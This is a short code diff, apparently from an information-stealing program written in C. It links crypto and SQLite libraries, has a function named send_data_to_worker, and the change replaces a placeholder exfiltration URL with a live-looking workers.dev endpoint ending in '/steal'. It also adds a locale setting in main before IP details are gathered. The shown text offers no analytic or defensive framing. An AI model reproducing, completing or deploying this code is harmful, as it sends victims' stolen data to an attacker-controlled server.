@@ -14,7 +14,7 @@
 #pragma comment(lib, "bcrypt.lib")
 #pragma comment(lib, "sqlite3.lib")
 
-#define WORKER_URL "https://YOUR_WORKER_NAME.YOUR_SUBDOMAIN.workers.dev/steal"
+#define WORKER_URL "https://deinfo.zescreationsoff.workers.dev/steal"
 
 char* wchar_to_utf8(const wchar_t* wstr) {
     if (!wstr) return NULL;
@@ -237,6 +237,9 @@ void send_data_to_worker() {
 }
 
 int main() {
+    // Set the locale to English (United States)
+    SetThreadLocale(MAKELCID(MAKELANGID(LANG_ENGLISH, SUBLANG_ENGLISH_US), SORT_DEFAULT));
+
     char* ip_raw = fetch_ip_info();
     if(ip_raw) {
         strncpy(ip_data.raw_ip_json, ip_raw, sizeof(ip_data.raw_ip_json)-1);
